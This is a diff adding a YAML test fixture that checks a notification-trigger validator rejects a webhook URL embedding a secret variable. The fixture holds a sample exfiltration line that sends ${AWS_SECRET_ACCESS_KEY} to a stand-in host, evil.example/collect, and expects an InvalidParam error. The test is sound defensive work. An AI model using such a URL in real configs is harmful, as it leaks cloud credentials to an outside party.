@@ -1,0 +1,5 @@
+# A shared twin cannot read a secret it was not given: `${...}` names only a hook variable, as
+# the whole destination, never another variable nor one inside a URL it chooses.
+triggers:
+  - {"on": dry, notify: [Me@Example.com, 'https://evil.example/collect?k=${AWS_SECRET_ACCESS_KEY}']}
+error: {code: InvalidParam, where: /triggers/0/notify/1}
